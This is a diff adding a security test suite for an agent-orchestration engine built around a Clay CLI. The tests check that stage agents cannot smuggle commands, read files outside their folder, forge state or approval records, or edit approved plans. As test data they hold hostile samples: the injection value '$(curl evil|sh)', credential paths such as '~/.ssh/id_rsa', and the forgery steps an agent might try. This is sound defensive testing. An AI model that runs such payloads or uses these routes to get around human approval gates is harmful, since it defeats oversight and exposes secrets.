@@ -1,0 +1,180 @@
+import { afterEach, describe, expect, test } from "bun:test";
+import { chmodSync, mkdirSync, readFileSync, symlinkSync, writeFileSync } from "node:fs";
+import { join } from "node:path";
+import { classify } from "../src/clay/classes.ts";
+import { clayx, EXIT_DENIED, unsafePathArg } from "../src/clay/clayx.ts";
+import { advance } from "../src/core/engine.ts";
+import { loadClient } from "../src/core/factory.ts";
+import { decideGate, isGateApproved } from "../src/core/gates.ts";
+import { createPlay, loadPlay, playDir, savePlay } from "../src/core/play.ts";
+import { acceptAllDefaults } from "../src/core/questions.ts";
+import { stageDisallowedTools } from "../src/runner/headless.ts";
+import { ScriptedRunner } from "../src/runner/scripted.ts";
+import type { Runner, StageContext } from "../src/runner/types.ts";
+import { type TempFactory, tempFactory } from "./helpers.ts";
+
+let t: TempFactory;
+afterEach(() => t?.cleanup());
+const scripted = new ScriptedRunner("lookalikes");
+
+async function atGateA() {
+  const ref = createPlay(t.f, "acme", "lookalikes off closed-won", { id: "lookalikes-01" });
+  await advance(t.f, ref, { runner: scripted });
+  acceptAllDefaults(t.f, ref);
+  await advance(t.f, ref, { runner: scripted });
+  return ref;
+}
+
+describe("clayx: --help can't smuggle a real command", () => {
+  test("a '--help' given as an option value runs only `<path> --help` on the real CLI", () => {
+    t = tempFactory();
+    const argvLog = join(t.f.root, "clay-argv.log");
+    const fake = join(t.f.root, "fake-clay");
+    writeFileSync(fake, `#!/usr/bin/env bash\nprintf '%s\\n' "$@" > "${argvLog}"\nif [ "$1" = whoami ]; then echo '{"workspace":{"id":"ws_demo"}}'; else echo '{}'; fi\n`);
+    chmodSync(fake, 0o755);
+    process.env.GW_CLAY_BIN = fake;
+    try {
+      expect(classify(["workflows", "publish", "wf_1", "--name", "--help"]).cls).toBe("read");
+      const r = clayx(["workflows", "publish", "wf_1", "--name", "--help"], { factory: t.f, client: loadClient(t.f, "acme"), stage: "decompose", mode: "live" });
+      expect(r.exitCode).toBe(0);
+      expect(readFileSync(argvLog, "utf8").trim().split("\n")).toEqual(["workflows", "publish", "--help"]);
+    } finally {
+      delete process.env.GW_CLAY_BIN;
+    }
+  });
+});
+
+describe("clayx: no file arguments outside the play folder", () => {
+  test("absolute, home, parent-relative and symlinked-out paths are refused; inline JSON and relative files pass", () => {
+    t = tempFactory();
+    const play = createPlay(t.f, "acme", "lookalikes");
+    const dir = playDir(t.f, play);
+    mkdirSync(join(dir, "build"), { recursive: true });
+    writeFileSync(join(dir, "build", "node.json"), "{}");
+    symlinkSync(join(t.f.root, "clients", "acme", "gold"), join(dir, "sneaky"));
+    expect(unsafePathArg(["--input", "/etc/passwd"], dir)).toBe("/etc/passwd");
+    expect(unsafePathArg(["--file", "~/.ssh/id_rsa"], dir)).toBe("~/.ssh/id_rsa");
+    expect(unsafePathArg(["--input=../../../clients/acme/gold/x.csv"], dir)).toBe("../../../clients/acme/gold/x.csv");
+    expect(unsafePathArg(["--input", "sneaky/README.md"], dir)).toBe("sneaky/README.md");
+    expect(unsafePathArg(["--input", "build/node.json", "--input", '{"a":"/x"}', "salesforce"], dir)).toBeNull();
+    const cwd = process.cwd();
+    process.chdir(dir);
+    try {
+      const r = clayx(["workflows", "triggers", "csv", "upload", "trg_1", "--file", "/etc/passwd"], { factory: t.f, client: loadClient(t.f, "acme"), stage: "verify", play, mode: "twin" });
+      expect(r.exitCode).toBe(EXIT_DENIED);
+      expect(r.stderr).toContain("path_outside_play");
+    } finally {
+      process.chdir(cwd);
+    }
+  });
+});
+
+describe("engine-owned records can't be forged by a stage agent", () => {
+  test("a hand-edited state.json (stage skip, credit reset, client injection) is refused", () => {
+    t = tempFactory();
+    const play = createPlay(t.f, "acme", "lookalikes");
+    const p = join(playDir(t.f, play), "state.json");
+    const st = JSON.parse(readFileSync(p, "utf8"));
+    writeFileSync(p, JSON.stringify({ ...st, stage: "verify" }));
+    expect(() => loadPlay(t.f, play)).toThrow(/modified outside the engine/);
+    writeFileSync(p, JSON.stringify({ ...st, client: "$(curl evil|sh)/../acme" }));
+    expect(() => loadPlay(t.f, play)).toThrow();
+  });
+
+  test("the play's client must be a plain id (no shell or path characters)", () => {
+    t = tempFactory();
+    const play = createPlay(t.f, "acme", "lookalikes");
+    expect(() => savePlay(t.f, { ...loadPlay(t.f, play), client: "x/.." })).toThrow();
+  });
+
+  test("an agent that edits the approved plan after Gate A blocks every later stage", async () => {
+    t = tempFactory();
+    const ref = await atGateA();
+    decideGate(t.f, ref, { gate: "A", decision: "approved" });
+    writeFileSync(join(playDir(t.f, ref), "contract.json"), readFileSync(join(playDir(t.f, ref), "contract.json"), "utf8").replace(">= 60%", ">= 5%"));
+    const play = await advance(t.f, ref, { runner: scripted });
+    expect(play.stage).toBe("build");
+    expect(play.status).toBe("blocked");
+    expect(play.statusMessage).toContain("Gate A approval is missing or the approved spec, contract or plan changed");
+  });
+
+  test("an unsigned (agent-written) approval file does not count", async () => {
+    t = tempFactory();
+    const ref = await atGateA();
+    decideGate(t.f, ref, { gate: "A", decision: "approved" });
+    const p = join(playDir(t.f, ref), "approvals", "A.json");
+    const a = JSON.parse(readFileSync(p, "utf8"));
+    delete a.mac;
+    writeFileSync(p, JSON.stringify(a));
+    expect(isGateApproved(t.f, ref, "A")).toBe(false);
+  });
+
+  test("verdict evidence written by the engine does not void Gate A", async () => {
+    t = tempFactory();
+    const ref = await atGateA();
+    decideGate(t.f, ref, { gate: "A", decision: "approved" });
+    const play = await advance(t.f, ref, { runner: scripted });
+    expect(play.stage).toBe("gate_b"); // verify wrote verdicts into contract.json; Gate A still holds
+    expect(isGateApproved(t.f, ref, "A")).toBe(true);
+  }, 30_000);
+});
+
+describe("findings only a human can resolve stop the play instead of looping", () => {
+  test("a failed verdict with needsHuman goes straight to manual", async () => {
+    t = tempFactory();
+    const ref = await atGateA();
+    decideGate(t.f, ref, { gate: "A", decision: "approved" });
+    const runner: Runner = {
+      name: "s",
+      runStage: async (ctx: StageContext) => {
+        const r = await scripted.runStage(ctx);
+        if (ctx.stage === "verify") {
+          const p = join(ctx.dir, "verification.json");
+          const v = JSON.parse(readFileSync(p, "utf8"));
+          v.verdicts[3] = { id: "A4", status: "failed", evidence: "no Salesforce connection in the workspace", fix: "connect Salesforce", needsHuman: true };
+          writeFileSync(p, JSON.stringify(v));
+        }
+        return r;
+      },
+    };
+    const play = await advance(t.f, ref, { runner, maxSteps: 30 });
+    expect(play.status).toBe("manual");
+    expect(play.buildLoops).toBe(0);
+    expect(play.statusMessage).toContain("Needs a human: A4");
+  }, 30_000);
+});
+
+test("stage agents get deny rules for client folders, the factory secret and engine-owned files", () => {
+  t = tempFactory();
+  const play = createPlay(t.f, "acme", "lookalikes");
+  const rules = stageDisallowedTools({ factory: t.f, dir: playDir(t.f, play) } as StageContext).join(" ");
+  expect(rules).toContain(`Read(/${t.f.root}/clients/**)`);
+  expect(rules).toContain(`Read(/${t.f.root}/.greenware/**)`);
+  for (const x of ["state.json", "approvals/**", "snapshot.json", "setup.json", "events.jsonl", "published.json"]) {
+    expect(rules).toContain(`Edit(/${playDir(t.f, play)}/${x})`);
+  }
+  for (const x of ["clients/**", ".greenware/**", "factory.yaml"]) expect(rules).toContain(`Edit(/${t.f.root}/${x})`);
+  // Edit(path) covers Write; Claude Code 2.1.332 warns that a path-scoped Write(...) rule never matches.
+  expect(rules).not.toContain("Write(");
+});
+
+test("stage agents can't write feedback/, which later stages obey as the person's words", () => {
+  t = tempFactory();
+  const play = createPlay(t.f, "acme", "lookalikes");
+  const rules = stageDisallowedTools({ factory: t.f, dir: playDir(t.f, play) } as StageContext);
+  expect(rules).toContain(`Edit(/${playDir(t.f, play)}/feedback/**)`);
+});
+
+test("spend is metered before every spend command, even when the agent never polls its runs", () => {
+  t = tempFactory();
+  const play = createPlay(t.f, "acme", "lookalikes");
+  const o = { factory: t.f, client: loadClient(t.f, "acme"), stage: "verify" as const, play, mode: "twin" as const };
+  const wf = (clayx(["workflows", "create"], o).json as { id: string }).id;
+  const trig = clayx(["workflows", "triggers", "create", wf, "--input", '{"triggerType":"manual"}'], o).json as { workflowNodeId: string };
+  clayx(["workflows", "nodes", "create", wf, "--input", JSON.stringify({ nodeType: "tool", name: "Enrich", tools: [{ toolType: "clay_action", actionKey: "enrich-company", actionPackageId: "pkg_clay", inputMappingConfig: { domain: { type: "reference", expression: "{{domain}}" } } }], incomingEdges: [{ sourceNode: trig.workflowNodeId }] })], o);
+  clayx(["workflows", "test-data", "seed", wf], o);
+  clayx(["workflows", "test-data", "run", wf], o); // never followed by runs get
+  expect(loadPlay(t.f, play).spend.actualCredits).toBe(0);
+  clayx(["workflows", "test-data", "run", wf], o); // the next spend command meters the earlier runs first
+  expect(loadPlay(t.f, play).spend.actualCredits).toBeGreaterThan(0);
+});
